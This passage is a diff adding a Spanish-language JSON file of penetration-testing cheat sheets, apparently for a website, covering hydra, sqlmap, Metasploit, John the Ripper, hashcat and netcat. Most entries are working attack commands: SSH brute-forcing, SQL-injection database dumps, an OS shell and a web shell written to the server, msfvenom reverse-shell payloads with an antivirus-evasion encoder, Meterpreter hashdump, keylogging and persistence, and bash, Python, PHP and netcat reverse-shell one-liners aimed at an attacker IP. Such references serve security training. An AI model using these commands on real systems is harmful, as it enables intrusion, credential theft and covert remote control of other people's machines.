+            "cmd": "hydra -l user -P pass.txt -e n <ip> ssh"
+          },
+          {
+            "desc": "Restaurar sesion anterior",
+            "cmd": "hydra -R"
+          },
+          {
+            "desc": "Detener en el primer exito",
+            "cmd": "hydra -l user -P pass.txt -f <ip> ssh"
+          },
+          {
+            "desc": "Verbose con resultados",
+            "cmd": "hydra -l user -P pass.txt -V -f <ip> ssh"
+          },
+          {
+            "desc": "Output a archivo",
+            "cmd": "hydra -l user -P pass.txt -o resultados.txt <ip> ssh"
+          }
+        ]
+      },
+      {
+        "name": "Wordlists",
+        "commands": [
+          {
+            "desc": "Rockyou (contrasenas comunes)",
+            "cmd": "/usr/share/wordlists/rockyou.txt"
+          },
+          {
+            "desc": "SecLists common passwords",
+            "cmd": "/usr/share/wordlists/seclists/Passwords/Common-Credentials/10-million-password-list-top-10000.txt"
+          },
+          {
+            "desc": "Generar wordlist con crunch",
+            "cmd": "crunch 8 8 -t @@@@%%%% -o wordlist.txt"
+          },
+          {
+            "desc": "Generar con CeWL (de web)",
+            "cmd": "cewl http://target.com -w wordlist.txt -d 2 -m 5"
+          }
+        ]
+      }
+    ]
+  },
+  "sqlmap": {
+    "title": "SQLMap Cheat Sheet",
+    "description": "Explotacion automatizada de inyeccion SQL: deteccion, enumeracion de bases de datos, extraccion de datos y post-explotacion.",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"2\"><ellipse cx=\"12\" cy=\"5\" rx=\"9\" ry=\"3\"/><path d=\"M21 12c0 1.66-4 3-9 3s-9-1.34-9-3\"/><path d=\"M3 5v14c0 1.66 4 3 9 3s9-1.34 9-3V5\"/></svg>",
+    "sections": [
+      {
+        "name": "Deteccion y Enumeracion Basica",
+        "commands": [
+          {
+            "desc": "Detectar inyeccion en URL",
+            "cmd": "sqlmap -u \"http://target.com/page?id=1\""
+          },
+          {
+            "desc": "Detectar con POST data",
+            "cmd": "sqlmap -u \"http://target.com/login\" --data=\"user=admin&pass=123\""
+          },
+          {
+            "desc": "Detectar con cookie",
+            "cmd": "sqlmap -u \"http://target.com/page?id=1\" --cookie=\"session=abc\""
+          },
+          {
+            "desc": "Nivel de testing (1-5)",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" --level=5"
+          },
+          {
+            "desc": "Riesgo (1-3)",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" --risk=3"
+          },
+          {
+            "desc": "Enumerar bases de datos",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" --dbs"
+          },
+          {
+            "desc": "Enumerar usuarios del DBMS",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" --users"
+          },
+          {
+            "desc": "Enumerar contrasenas",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" --passwords"
+          },
+          {
+            "desc": "Enumerar privilegios",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" --privileges"
+          },
+          {
+            "desc": "Verificar si es DBA",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" --is-dba"
+          }
+        ]
+      },
+      {
+        "name": "Extraccion de Datos",
+        "commands": [
+          {
+            "desc": "Listar tablas de una DB",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" -D nombre_db --tables"
+          },
+          {
+            "desc": "Listar columnas de una tabla",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" -D nombre_db -T tabla --columns"
+          },
+          {
+            "desc": "Dumpear tabla completa",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" -D nombre_db -T tabla --dump"
+          },
+          {
+            "desc": "Dumpear todas las tablas",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" -D nombre_db --dump-all"
+          },
+          {
+            "desc": "Dumpear columnas especificas",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" -D nombre_db -T tabla -C \"user,pass\" --dump"
+          },
+          {
+            "desc": "Excluir BDs del dump",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" --dump-all --exclude-sysdbs"
+          },
+          {
+            "desc": "Count de filas en tabla",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" -D db -T users --count"
+          }
+        ]
+      },
+      {
+        "name": "Inyeccion Directa y Custom",
+        "commands": [
+          {
+            "desc": "Inyeccion con POST data",
+            "cmd": "sqlmap -u \"http://target.com/login\" --data=\"user=admin&pass=*\" -p user"
+          },
+          {
+            "desc": "Inyeccion en header custom",
+            "cmd": "sqlmap -u \"http://target.com/api\" --headers=\"X-Forwarded-For: *\""
+          },
+          {
+            "desc": "Tecnica especifica",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" --technique=BEU"
+          },
+          {
+            "desc": "Inyeccion blind boolean",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" --technique=B"
+          },
+          {
+            "desc": "Inyeccion time-based",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" --technique=T"
+          },
+          {
+            "desc": "Inyeccion UNION-based",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" --technique=U --union-cols=10"
+          },
+          {
+            "desc": "Forzar DBMS especifico",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" --dbms=mysql"
+          }
+        ]
+      },
+      {
+        "name": "Sesiones y Persistencia",
+        "commands": [
+          {
+            "desc": "Guardar sesion",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" -s session.sqlite"
+          },
+          {
+            "desc": "Cargar sesion previa",
+            "cmd": "sqlmap -s session.sqlite"
+          },
+          {
+            "desc": "Request desde archivo",
+            "cmd": "sqlmap -r request.txt"
+          },
+          {
+            "desc": "Flush session",
+            "cmd": "sqlmap --flush-session"
+          },
+          {
+            "desc": "Tamper script (WAF bypass)",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" --tamper=space2comment,between"
+          },
+          {
+            "desc": "Multiples tamper",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" --tamper=space2comment,between,randomcase"
+          }
+        ]
+      },
+      {
+        "name": "Post-Explotacion",
+        "commands": [
+          {
+            "desc": "Shell del SO",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" --os-shell"
+          },
+          {
+            "desc": "SQL Shell",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" --sql-shell"
+          },
+          {
+            "desc": "Leer archivo del servidor",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" --file-read=/etc/passwd"
+          },
+          {
+            "desc": "Escribir archivo en servidor",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" --file-write=shell.php --file-dest=/var/www/html/shell.php"
+          },
+          {
+            "desc": "Query SQL personalizada",
+            "cmd": "sqlmap -u \"http://target.com/?id=1\" --sql-query=\"SELECT version()\""
+          },
+          {
+            "desc": "Forzar SSL",
+            "cmd": "sqlmap -u \"https://target.com/?id=1\" --force-ssl"
+          }
+        ]
+      }
+    ]
+  },
+  "metasploit": {
+    "title": "Metasploit Cheat Sheet",
+    "description": "Framework de explotacion: modulos, payloads, post-explotacion, Meterpreter, pivot y generacion de payloads.",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"2\"><polygon points=\"12 2 15.09 8.26 22 9.27 17 14.14 18.18 21.02 12 17.77 5.82 21.02 7 14.14 2 9.27 8.91 8.26 12 2\"/></svg>",
+    "sections": [
+      {
+        "name": "Consola y Busqueda",
+        "commands": [
+          {
+            "desc": "Iniciar Metasploit Console",
+            "cmd": "msfconsole"
+          },
+          {
+            "desc": "Iniciar modo quiet",
+            "cmd": "msfconsole -q"
+          },
+          {
+            "desc": "Buscar exploit por nombre",
+            "cmd": "search type:exploit name:smb"
+          },
+          {
+            "desc": "Buscar por plataforma",
+            "cmd": "search platform:windows type:exploit"
+          },
+          {
+            "desc": "Buscar payloads",
+            "cmd": "search type:payload windows/meterpreter"
+          },
+          {
+            "desc": "Buscar por CVE",
+            "cmd": "search cve:2017-0144"
+          },
+          {
+            "desc": "Usar modulo",
+            "cmd": "use exploit/windows/smb/ms17_010_eternalblue"
+          },
+          {
+            "desc": "Info del modulo",
+            "cmd": "info"
+          },
+          {
+            "desc": "Ver opciones",
+            "cmd": "show options"
+          },
+          {
+            "desc": "Ver payload disponible",
+            "cmd": "show payloads"
+          },
+          {
+            "desc": "Back al menu anterior",
+            "cmd": "back"
+          }
+        ]
+      },
+      {
+        "name": "Configuracion y Explotacion",
+        "commands": [
+          {
+            "desc": "Configurar IP remota",
+            "cmd": "set RHOSTS <ip>"
+          },
+          {
+            "desc": "Configurar puerto remoto",
+            "cmd": "set RPORT 445"
+          },
+          {
+            "desc": "Configurar IP local",
+            "cmd": "set LHOST 10.10.14.5"
+          },
+          {
+            "desc": "Configurar puerto local",
+            "cmd": "set LPORT 4444"
+          },
+          {
+            "desc": "Configurar payload",
+            "cmd": "set PAYLOAD windows/x64/meterpreter/reverse_tcp"
+          },
+          {
+            "desc": "Configurar opciones globales",
+            "cmd": "setg RHOSTS 192.168.1.0/24"
+          },
+          {
+            "desc": "Ejecutar exploit",
+            "cmd": "exploit"
+          },
+          {
+            "desc": "Ejecutar como job en background",
+            "cmd": "exploit -j"
+          },
+          {
+            "desc": "Ejecutar modulo auxiliar",
+            "cmd": "run"
+          },
+          {
+            "desc": "Check si es vulnerable",
+            "cmd": "check"
+          }
+        ]
+      },
+      {
+        "name": "Meterpreter",
+        "commands": [
+          {
+            "desc": "Shell del sistema",
+            "cmd": "shell"
+          },
+          {
+            "desc": "Ver sistema operativo",
+            "cmd": "sysinfo"
+          },
+          {
+            "desc": "Ver usuario actual",
+            "cmd": "getuid"
+          },
+          {
+            "desc": "Ver ID de proceso",
+            "cmd": "getpid"
+          },
+          {
+            "desc": "Listar procesos",
+            "cmd": "ps"
+          },
+          {
+            "desc": "Migrar a otro proceso",
+            "cmd": "migrate <PID>"
+          },
+          {
+            "desc": "Privilege escalation",
+            "cmd": "getsystem"
+          },
+          {
+            "desc": "Hashes de contrasenas",
+            "cmd": "hashdump"
+          },
+          {
+            "desc": "Ejecutar comando",
+            "cmd": "execute -f cmd.exe -i"
+          },
+          {
+            "desc": "Descargar archivo",
+            "cmd": "download /ruta/archivo ./local"
+          },
+          {
+            "desc": "Subir archivo",
+            "cmd": "upload ./local /ruta/destino"
+          },
+          {
+            "desc": "Screenshot",
+            "cmd": "screenshot"
+          },
+          {
+            "desc": "Keylogger start",
+            "cmd": "keyscan_start"
+          },
+          {
+            "desc": "Keylogger dump",
+            "cmd": "keyscan_dump"
+          },
+          {
+            "desc": "Persistencia",
+            "cmd": "persistence -U -i 10 -p 4444 -r <ip>"
+          }
+        ]
+      },
+      {
+        "name": "Post-Explotacion",
+        "commands": [
+          {
+            "desc": "Enum drives",
+            "cmd": "post/windows/gather/enum_drives"
+          },
+          {
+            "desc": "Info del sistema",
+            "cmd": "post/windows/gather/enum_applications"
+          },
+          {
+            "desc": "Historial de navegadores",
+            "cmd": "post/windows/gather/enum_browser_history"
+          },
+          {
+            "desc": "Dump de credenciales",
+            "cmd": "post/windows/gather/smart_hashdump"
+          },
+          {
+            "desc": "Enum shares",
+            "cmd": "post/windows/gather/enum_shares"
+          },
+          {
+            "desc": "SSH key persistence",
+            "cmd": "post/linux/manage/sshkey_persistence"
+          }
+        ]
+      },
+      {
+        "name": "Generacion de Payloads (msfvenom)",
+        "commands": [
+          {
+            "desc": "Windows reverse TCP (exe)",
+            "cmd": "msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.10.14.5 LPORT=4444 -f exe -o shell.exe"
+          },
+          {
+            "desc": "Linux reverse ELF",
+            "cmd": "msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=10.10.14.5 LPORT=4444 -f elf -o shell.elf"
+          },
+          {
+            "desc": "PHP reverse",
+            "cmd": "msfvenom -p php/meterpreter/reverse_tcp LHOST=10.10.14.5 LPORT=4444 -f raw -o shell.php"
+          },
+          {
+            "desc": "Python reverse",
+            "cmd": "msfvenom -p python/meterpreter/reverse_tcp LHOST=10.10.14.5 LPORT=4444 -f raw -o shell.py"
+          },
+          {
+            "desc": "Shellcode Windows x64",
+            "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.5 LPORT=4444 -f raw"
+          },
+          {
+            "desc": "Payload con encoder (bypass AV)",
+            "cmd": "msfvenom -p windows/shell_reverse_tcp LHOST=10.10.14.5 LPORT=4444 -e x86/shikata_ga_nai -i 5 -f exe -o encoded.exe"
+          },
+          {
+            "desc": "Listar payloads",
+            "cmd": "msfvenom --list payloads"
+          },
+          {
+            "desc": "Listar encoders",
+            "cmd": "msfvenom --list encoders"
+          },
+          {
+            "desc": "Listar formatos",
+            "cmd": "msfvenom --list formats"
+          }
+        ]
+      },
+      {
+        "name": "Handlers (Escuchar)",
+        "commands": [
+          {
+            "desc": "Handler reverse TCP",
+            "cmd": "use exploit/multi/handler"
+          },
+          {
+            "desc": "Set payload del handler",
+            "cmd": "set PAYLOAD windows/x64/meterpreter/reverse_tcp"
+          },
+          {
+            "desc": "Set LHOST y LPORT",
+            "cmd": "set LHOST 10.10.14.5 && set LPORT 4444"
+          },
+          {
+            "desc": "Ejecutar handler",
+            "cmd": "exploit -j"
+          }
+        ]
+      },
+      {
+        "name": "Auxiliares Utiles",
+        "commands": [
+          {
+            "desc": "Scanner de puertos",
+            "cmd": "use auxiliary/scanner/portscan/tcp"
+          },
+          {
+            "desc": "Scanner SMB",
+            "cmd": "use auxiliary/scanner/smb/smb_version"
+          },
+          {
+            "desc": "Scanner SSH",
+            "cmd": "use auxiliary/scanner/ssh/ssh_version"
+          },
+          {
+            "desc": "Brute force SSH",
+            "cmd": "use auxiliary/scanner/ssh/ssh_login"
+          },
+          {
+            "desc": "SMB Login Check",
+            "cmd": "use auxiliary/scanner/smb/smb_login"
+          },
+          {
+            "desc": "DNS Enumeration",
+            "cmd": "use auxiliary/gather/dns_enum"
+          }
+        ]
+      }
+    ]
+  },
+  "john": {
+    "title": "John the Ripper Cheat Sheet",
+    "description": "Craqueo de contrasenas: wordlist, incremental, formatos hash soportados, unshadow y reglas de transformacion.",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"2\"><path d=\"M21 2l-2 2m-7.61 7.61a5.5 5.5 0 1 1-7.778 7.778 5.5 5.5 0 0 1 7.777-7.777zm0 0L15.5 7.5m0 0l3 3L22 7l-3-3m-3.5 3.5L19 4\"/></svg>",
+    "sections": [
+      {
+        "name": "Modos de Ataque",
+        "commands": [
+          {
+            "desc": "Wordlist basico",
+            "cmd": "john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt"
+          },
+          {
+            "desc": "Incremental (fuerza bruta)",
+            "cmd": "john --incremental hashes.txt"
+          },
+          {
+            "desc": "Incremental digitos",
+            "cmd": "john --incremental=digits hashes.txt"
+          },
+          {
+            "desc": "Incremental letras",
+            "cmd": "john --incremental=alpha hashes.txt"
+          },
+          {
+            "desc": "Modo single (info del usuario)",
+            "cmd": "john --single hashes.txt"
+          },
+          {
+            "desc": "Wordlist con reglas",
+            "cmd": "john --wordlist=rockyou.txt --rules hashes.txt"
+          },
+          {
+            "desc": "Especificar formato hash",
+            "cmd": "john --format=raw-md5 hashes.txt"
+          },
+          {
+            "desc": "Forzar formato",
+            "cmd": "john --format=raw-sha256 hashes.txt"
+          }
+        ]
+      },
+      {
+        "name": "Formatos Hash",
+        "commands": [
+          {
+            "desc": "Ver formatos disponibles",
+            "cmd": "john --list=formats"
+          },
+          {
+            "desc": "MD5 raw",
+            "cmd": "john --format=raw-md5 hashes.txt"
+          },
+          {
+            "desc": "SHA-1 raw",
+            "cmd": "john --format=raw-sha1 hashes.txt"
+          },
+          {
+            "desc": "SHA-256 raw",
+            "cmd": "john --format=raw-sha256 hashes.txt"
+          },
+          {
+            "desc": "SHA-512 raw",
+            "cmd": "john --format=raw-sha512 hashes.txt"
+          },
+          {
+            "desc": "NTLM",
+            "cmd": "john --format=nt hashes.txt"
+          },
+          {
+            "desc": "bcrypt",
+            "cmd": "john --format=bcrypt hashes.txt"
+          },
+          {
+            "desc": "Linux shadow",
+            "cmd": "john --format=sha512crypt hashes.txt"
+          },
+          {
+            "desc": "MySQL",
+            "cmd": "john --format=mysql hashes.txt"
+          },
+          {
+            "desc": "NetNTLMv2",
+            "cmd": "john --format=netntlmv2 hashes.txt"
+          }
+        ]
+      },
+      {
+        "name": "Resultados y Progreso",
+        "commands": [
+          {
+            "desc": "Ver contrasenas crackeadas",
+            "cmd": "john --show hashes.txt"
+          },
+          {
+            "desc": "Ver progreso",
+            "cmd": "john --status"
+          },
+          {
+            "desc": "Crackear con pot file",
+            "cmd": "john --pot=my.pot hashes.txt"
+          },
+          {
+            "desc": "Resetear sesion",
+            "cmd": "john --restore"
+          },
+          {
+            "desc": "Forzar crackeo",
+            "cmd": "john --force hashes.txt"
+          }
+        ]
+      },
+      {
+        "name": "Preprocesamiento",
+        "commands": [
+          {
+            "desc": "Unir /etc/passwd con /etc/shadow",
+            "cmd": "unshadow /etc/passwd /etc/shadow > hashes.txt"
+          },
+          {
+            "desc": "SSH key a hash",
+            "cmd": "ssh2john id_rsa > ssh_hash.txt"
+          },
+          {
+            "desc": "RAR a hash",
+            "cmd": "rar2john archivo.rar > rar_hash.txt"
+          },
+          {
+            "desc": "ZIP a hash",
+            "cmd": "zip2john archivo.zip > zip_hash.txt"
+          },
+          {
+            "desc": "Office a hash",
+            "cmd": "office2john archivo.docx > office_hash.txt"
+          },
+          {
+            "desc": "PDF a hash",
+            "cmd": "pdf2john archivo.pdf > pdf_hash.txt"
+          },
+          {
+            "desc": "Keepass a hash",
+            "cmd": "keepass2john database.kdbx > keepass_hash.txt"
+          }
+        ]
+      },
+      {
+        "name": "Reglas de Transformacion",
+        "commands": [
+          {
+            "desc": "Regla :all",
+            "cmd": "john --wordlist=rockyou.txt --rules=all hashes.txt"
+          },
+          {
+            "desc": "Regla best64",
+            "cmd": "john --wordlist=rockyou.txt --rules=best64 hashes.txt"
+          },
+          {
+            "desc": "Regla d3ad0ne",
+            "cmd": "john --wordlist=rockyou.txt --rules=d3ad0ne hashes.txt"
+          },
+          {
+            "desc": "Regla dive",
+            "cmd": "john --wordlist=rockyou.txt --rules=dive hashes.txt"
+          },
+          {
+            "desc": "Regla OneRule",
+            "cmd": "john --wordlist=rockyou.txt --rules=OneRule hashes.txt"
+          }
+        ]
+      }
+    ]
+  },
+  "hashcat": {
+    "title": "Hashcat Cheat Sheet",
+    "description": "Craqueo GPU-avanzado: modos de hash, ataques por diccionario, mascara, combinator, reglas y potfiles.",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"2\"><path d=\"M12 2v20m-7-7h14m-14-6h14\"/></svg>",
+    "sections": [
+      {
+        "name": "Modos de Hash Comunes",
+        "commands": [
+          {
+            "desc": "MD5",
+            "cmd": "hashcat -m 0 hashes.txt wordlist.txt"
+          },
+          {
+            "desc": "SHA-1",
+            "cmd": "hashcat -m 100 hashes.txt wordlist.txt"
+          },
+          {
+            "desc": "SHA-256",
+            "cmd": "hashcat -m 1400 hashes.txt wordlist.txt"
+          },
+          {
+            "desc": "SHA-512",
+            "cmd": "hashcat -m 1700 hashes.txt wordlist.txt"
+          },
+          {
+            "desc": "NTLM",
+            "cmd": "hashcat -m 1000 hashes.txt wordlist.txt"
+          },
+          {
+            "desc": "NetNTLMv2",
+            "cmd": "hashcat -m 5600 hashes.txt wordlist.txt"
+          },
+          {
+            "desc": "bcrypt",
+            "cmd": "hashcat -m 3200 hashes.txt wordlist.txt"
+          },
+          {
+            "desc": "MD5crypt ($1$)",
+            "cmd": "hashcat -m 500 hashes.txt wordlist.txt"
+          },
+          {
+            "desc": "SHA-512crypt ($6$)",
+            "cmd": "hashcat -m 1800 hashes.txt wordlist.txt"
+          },
+          {
+            "desc": "MySQL 4.1+",
+            "cmd": "hashcat -m 300 hashes.txt wordlist.txt"
+          },
+          {
+            "desc": "Kerberoast (TGS)",
+            "cmd": "hashcat -m 13100 hashes.txt wordlist.txt"
+          },
+          {
+            "desc": "DCC2 (MS Cache v2)",
+            "cmd": "hashcat -m 2100 hashes.txt wordlist.txt"
+          }
+        ]
+      },
+      {
+        "name": "Modos de Ataque",
+        "commands": [
+          {
+            "desc": "Diccionario (-a 0)",
+            "cmd": "hashcat -m 0 -a 0 hashes.txt wordlist.txt"
+          },
+          {
+            "desc": "Combinacion (-a 1)",
+            "cmd": "hashcat -m 0 -a 1 hashes.txt wordlist1.txt wordlist2.txt"
+          },
+          {
+            "desc": "Mascara / Fuerza Bruta (-a 3)",
+            "cmd": "hashcat -m 0 -a 3 hashes.txt ?a?a?a?a?a"
+          },
+          {
+            "desc": "Mascara con charset fijo",
+            "cmd": "hashcat -m 0 -a 3 hashes.txt ?u?l?l?l?l?d?d"
+          },
+          {
+            "desc": "Hybrid Wordlist+Mask",
+            "cmd": "hashcat -m 0 -a 6 hashes.txt wordlist.txt ?a?a?a?a"
+          },
+          {
+            "desc": "Hybrid Mask+Wordlist",
+            "cmd": "hashcat -m 0 -a 7 hashes.txt ?a?a?a?a wordlist.txt"
+          },
+          {
+            "desc": "Ataque con reglas",
+            "cmd": "hashcat -m 0 -a 0 hashes.txt wordlist.txt -r rules/best64.rule"
+          },
+          {
+            "desc": "Multiples reglas",
+            "cmd": "hashcat -m 0 -a 0 hashes.txt wordlist.txt -r rule1.rule -r rule2.rule"
+          }
+        ]
+      },
+      {
+        "name": "Charsets para Mascara",
+        "commands": [
+          {
+            "desc": "?l = minusculas (a-z)",
+            "cmd": "hashcat -m 0 -a 3 hashes.txt ?l?l?l?l"
+          },
+          {
+            "desc": "?u = mayusculas (A-Z)",
+            "cmd": "hashcat -m 0 -a 3 hashes.txt ?u?u?u?u"
+          },
+          {
+            "desc": "?d = digitos (0-9)",
+            "cmd": "hashcat -m 0 -a 3 hashes.txt ?d?d?d?d"
+          },
+          {
+            "desc": "?s = especiales",
+            "cmd": "hashcat -m 0 -a 3 hashes.txt ?s?s?s?s"
+          },
+          {
+            "desc": "?a = todos los chars",
+            "cmd": "hashcat -m 0 -a 3 hashes.txt ?a?a?a?a"
+          },
+          {
+            "desc": "Custom charset",
+            "cmd": "hashcat -m 0 -a 3 -1 ?l?d hashes.txt ?1?1?1?1"
+          }
+        ]
+      },
+      {
+        "name": "Rendimiento",
+        "commands": [
+          {
+            "desc": "Forzar modo GPU",
+            "cmd": "hashcat -m 0 hashes.txt wordlist.txt -D 1"
+          },
+          {
+            "desc": "Forzar modo CPU",
+            "cmd": "hashcat -m 0 hashes.txt wordlist.txt -D 2"
+          },
+          {
+            "desc": "Kernels por acelerador",
+            "cmd": "hashcat -m 0 hashes.txt wordlist.txt -n 32"
+          },
+          {
+            "desc": "Optimizar kernel",
+            "cmd": "hashcat -m 0 hashes.txt wordlist.txt -O"
+          },
+          {
+            "desc": "Info de hardware",
+            "cmd": "hashcat -I"
+          },
+          {
+            "desc": "Benchmark",
+            "cmd": "hashcat -b"
+          },
+          {
+            "desc": "Benchmark de un modo",
+            "cmd": "hashcat -b -m 0"
+          }
+        ]
+      },
+      {
+        "name": "Potfile y Sesiones",
+        "commands": [
+          {
+            "desc": "Potfile custom",
+            "cmd": "hashcat -m 0 hashes.txt wordlist.txt --potfile-path=mypot.potfile"
+          },
+          {
+            "desc": "Ver hashes crackeados",
+            "cmd": "hashcat -m 0 hashes.txt --show"
+          },
+          {
+            "desc": "Show con hashes completos",
+            "cmd": "hashcat -m 0 hashes.txt --show --left"
+          },
+          {
+            "desc": "Iniciar sesion con nombre",
+            "cmd": "hashcat -m 0 hashes.txt wordlist.txt --session=sesion1"
+          },
+          {
+            "desc": "Restaurar sesion",
+            "cmd": "hashcat --restore --session=sesion1"
+          }
+        ]
+      },
+      {
+        "name": "Utilidades",
+        "commands": [
+          {
+            "desc": "Identificar tipo de hash",
+            "cmd": "hashid -f hash.txt"
+          },
+          {
+            "desc": "Generar hash para comparar",
+            "cmd": "hashcat -m 0 --stdout wordlist.txt"
+          },
+          {
+            "desc": "Output a archivo",
+            "cmd": "hashcat -m 0 hashes.txt wordlist.txt -o cracked.txt"
+          },
+          {
+            "desc": "Ignorar hashes invalidos",
+            "cmd": "hashcat -m 0 hashes.txt wordlist.txt --ignore-user-errors"
+          }
+        ]
+      }
+    ]
+  },
+  "netcat": {
+    "title": "Netcat Cheat Sheet",
+    "description": "La navaja suiza de redes: puertos, reverse shells, bind shells, transferencia de archivos y tunneling.",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"2\"><path d=\"M18 13v6a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2V8a2 2 0 0 1 2-2h6\"/><polyline points=\"15 3 21 3 21 9\"/><line x1=\"10\" y1=\"14\" x2=\"21\" y2=\"3\"/></svg>",
+    "sections": [
+      {
+        "name": "Escuchar y Conectar",
+        "commands": [
+          {
+            "desc": "Escuchar en un puerto",
+            "cmd": "nc -nlvp 4444"
+          },
+          {
+            "desc": "Conectar a un host y puerto",
+            "cmd": "nc <ip> <port>"
+          },
+          {
+            "desc": "Escuchar y guardar datos",
+            "cmd": "nc -nlvp 4444 > archivo_recibido"
+          },
+          {
+            "desc": "Enviar archivo",
+            "cmd": "nc -nlvp 4444 < archivo_enviar"
+          },
+          {
+            "desc": "Conexion con timeout",
+            "cmd": "nc -w 3 <ip> <port>"
+          },
+          {
+            "desc": "Conexion UDP",
+            "cmd": "nc -nlvu 4444"
+          },
+          {
+            "desc": "Verbose",
+            "cmd": "nc -nlvp 4444 -v"
+          },
+          {
+            "desc": "Output en modo hex",
+            "cmd": "nc -nlvp 4444 | xxd"
+          }
+        ]
+      },
+      {
+        "name": "Reverse Shells",
+        "commands": [
+          {
+            "desc": "Reverse shell TCP basico",
+            "cmd": "nc -e /bin/bash <ip-atacante> 4444"
+          },
+          {
+            "desc": "Reverse shell (sin -e, mkfifo)",
+            "cmd": "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc <ip> 4444 >/tmp/f"
+          },
+          {
+            "desc": "Reverse shell con Bash",
+            "cmd": "bash -i >& /dev/tcp/<ip>/4444 0>&1"
+          },
+          {
+            "desc": "Reverse shell con Python",
+            "cmd": "python -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"<ip>\",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])'"
+          },
+          {
+            "desc": "Reverse shell con PHP",
+            "cmd": "php -r '$sock=fsockopen(\"<ip>\",4444);exec(\"/bin/sh -i <&3 >&3 2>&3\");'"
+          },
+          {
+            "desc": "Reverse shell Socat (encrypted)",
+            "cmd": "socat OPENSSL:<ip>:4444,exec:/bin/sh"
+          }
+        ]
+      },
+      {
+        "name": "Bind Shells",
+        "commands": [
+          {
+            "desc": "Bind shell (escuchar en victima)",
+            "cmd": "nc -nlvp 4444 -e /bin/bash"
+          },
+          {
+            "desc": "Connectar al bind shell",
+            "cmd": "nc <ip-victima> 4444"
+          },
+          {
+            "desc": "Bind shell con PowerShell",
+            "cmd": "nc -nlvp 4444 -e powershell.exe"
+          }
+        ]
+      },
+      {
+        "name": "Transferencia de Archivos",
+        "commands": [
+          {
+            "desc": "Enviar archivo (receptor escucha)",
+            "cmd": "Receptor: nc -nlvp 4444 > archivo\nEmisor: nc <ip-receptor> 4444 < archivo"
+          },
+          {
+            "desc": "Transferir directorio completo",
+            "cmd": "tar cf - /directorio | nc -nlvp 4444\nnc -nlvp 4444 | tar xf -"
+          },
+          {
+            "desc": "Transferir con progreso",
+            "cmd": "pv archivo | nc <ip> 4444"
+          }
+        ]
+      },
+      {
+        "name": "Port Scanning",
+        "commands": [
+          {
+            "desc": "Scan de puertos TCP",
+            "cmd": "nc -zv <ip> 1-1000"
+          },
+          {
+            "desc": "Scan UDP",
+            "cmd": "nc -zvu <ip> 53"
+          },
+          {
+            "desc": "Verificar si puerto abierto",
+            "cmd": "nc -zv <ip> 4444"
+          },
+          {
+            "desc": "Escanear multiples puertos",
+            "cmd": "nc -zv <ip> 80 443 8080"
+          }
+        ]
+      },
+      {
+        "name": "Netcat Avanzado (Socat)",
+        "commands": [
+          {
+            "desc": "Socat: relay de puerto",
+            "cmd": "socat TCP-LISTEN:8080,fork TCP:127.0.0.1:80"
+          },
+          {
+            "desc": "Socat: reverse shell cifrada",
+            "cmd": "socat OPENSSL-LISTEN:4444,cert=server.pem,verify=0 EXEC:/bin/sh"
+          },
+          {
+            "desc": "Socat: TCP tunnel",
+            "cmd": "socat TCP-LISTEN:9999,fork TCP:target:22"
+          }
+        ]
+      }
+    ]
+  },
+  "python": {
+    "title": "Python Cheat Sheet",
+    "description": "Sintaxis, utilidades de red, servidores, expresiones regulares, manejo de archivos y one-liners ofensivos.",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"2\"><path d=\"M12 2L2 7l10 5 10-5-10-5zM2 17l10 5 10-5M2 12l10 5 10-5\"/></svg>",
+    "sections": [
+      {
+        "name": "Servidores y Red",
+        "commands": [
+          {
+            "desc": "Servidor HTTP local",
+            "cmd": "python3 -m http.server 8000"
+          },
+          {
+            "desc": "Servidor HTTP con directorio",
+            "cmd": "python3 -m http.server 8000 -d /var/www/html"
+          },
+          {
+            "desc": "Servidor HTTP con bind IP",
+            "cmd": "python3 -m http.server 8000 -b 0.0.0.0"
+          },
+          {
+            "desc": "Servidor FTP",
+            "cmd": "python3 -m pyftpdlib -p 21 -w"
+          },
+          {
+            "desc": "Servidor SMB",
+            "cmd": "impacket-smbserver share . -smb2support"
+          }
+        ]
+      },
+      {
